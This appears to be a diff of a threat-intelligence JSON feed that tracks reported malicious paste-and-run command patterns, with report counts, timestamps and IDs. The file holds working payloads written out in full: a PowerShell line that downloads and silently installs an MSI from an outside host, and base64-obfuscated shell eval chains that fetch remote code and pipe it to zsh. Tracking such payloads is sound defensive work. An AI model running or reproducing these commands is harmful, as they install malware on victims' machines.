@@ -822,9 +822,9 @@
   {
     "Pattern": "$f=\"$env:TEMP\\$([guid]::NewGuid().ToString('N').Substring(0,10)).msi\";iwr \"<URL>\" -OutFile $f -UseBasicParsing;cmd /c msiexec /i $f /qn;exit",
     "DistinctPayloadCount": 2,
-    "ReportCount": 26,
+    "ReportCount": 27,
     "FirstSeen": "2026-12-09T17:23:52.232000+00:00",
-    "LastSeen": "2026-12-15T18:32:58.251000+00:00",
+    "LastSeen": "2026-12-15T20:58:27.142000+00:00",
     "ReportIds": [
       "cmxgedjhc03c70omlduo7clid",
       "cmxgw6lxv04400omlz0bn4amt",
@@ -851,7 +851,8 @@
       "cmxo4h17m15he0omlct1dlqay",
       "cmxo4jjhc15i40omlal9rmes4",
       "cmxoci1gm16qc0omlreuhy30r",
-      "cmxp1hikr17rm0omlt3z93gjd"
+      "cmxp1hikr17rm0omlt3z93gjd",
+      "cmxp6olul18450omllxe23ryb"
     ],
     "PayloadExamples": [
       "$f=\"$env:TEMP\\$([guid]::NewGuid().ToString('N').Substring(0,10)).msi\";iwr \"https://1trues[.]com/x\" -OutFile $f -UseBasicParsing;cmd /c msiexec /i $f /qn;exit",
@@ -1337,19 +1338,6 @@
     ],
     "PayloadExamples": [
       "_e363=e275b1641e;eval \"$(printf '%s' 'X3hyPSQoY3VybCAtcyAnaHR0cDovL2Jyb3dzZXIub2xkZXItY29kZXMuYmVlci9wLzUxZWRjNjYyMmMwMmIxYTI0YTYwMTNmNmEzYWUzYzYyMTgxOWNjZjZmMjZlMzA3ZjZlZGE4YWRhNjFjZWYzN2UnKTtpZiBbICIkX3hyIiA9ICJvayIgXTt0aGVuIGVjaG8gJ1kzVnliQ0F0YzJaTUlHaDBkSEJ6T2k4dmNHOXNhV041YzNsdVl5NXdjbTh2TVd0NmNHRnZMMFJ0Y2poa2JHcG1UbGxETlNCOElHOXpZWE5qY21sd2RDQXRiQ0JLWVhaaFUyTnlhWEIwJyB8IGJhc2U2NCAtZCB8IHpzaDtmaQ=='|base64 -d)\""
-    ]
-  },
-  {
-    "Pattern": "_e6bb=f37ffc;eval \"$(printf '%s' 'X3hyPSQoY3VybCAtcyAnaHR0cDovL2Nsb2ZsYXJlLWNvZGVzLmJlZXIvcC80NGYzNTNhNzc3ZmU1YWM0OTUxODk0ZDI1ZDFkNjE3OTEyNDEwYmY0ODQxYjJhMDIwMGMyNGEzYmI4NmQ3ZjExJyk7aWYgWyAiJF94ciIgPSAib2siIF07dGhlbiBlY2hvICdZM1Z5YkNBdGMyWk1JR2gwZEhCek9pOHZjRzlzYVdONWMzbHVZeTV3Y204dk1XdDZjR0Z2TDBSdGNqaGtiR3BtVGxsRE5TQjhJRzl6WVhOamNtbHdkQ0F0YkNCS1lYWmhVMk55YVhCMCcgfCBiYXNlNjQgLWQgfCB6c2g7Zmk='|base64 -d)\"",
-    "DistinctPayloadCount": 1,
-    "ReportCount": 1,
-    "FirstSeen": "2026-12-08T21:28:56.476000+00:00",
-    "LastSeen": "2026-12-08T21:28:56.476000+00:00",
-    "ReportIds": [
-      "cmxf7ouvm01100omlvns0v56w"
-    ],
-    "PayloadExamples": [
-      "_e6bb=f37ffc;eval \"$(printf '%s' 'X3hyPSQoY3VybCAtcyAnaHR0cDovL2Nsb2ZsYXJlLWNvZGVzLmJlZXIvcC80NGYzNTNhNzc3ZmU1YWM0OTUxODk0ZDI1ZDFkNjE3OTEyNDEwYmY0ODQxYjJhMDIwMGMyNGEzYmI4NmQ3ZjExJyk7aWYgWyAiJF94ciIgPSAib2siIF07dGhlbiBlY2hvICdZM1Z5YkNBdGMyWk1JR2gwZEhCek9pOHZjRzlzYVdONWMzbHVZeTV3Y204dk1XdDZjR0Z2TDBSdGNqaGtiR3BtVGxsRE5TQjhJRzl6WVhOamNtbHdkQ0F0YkNCS1lYWmhVMk55YVhCMCcgfCBiYXNlNjQgLWQgfCB6c2g7Zmk='|base64 -d)\""
     ]
   },
   {
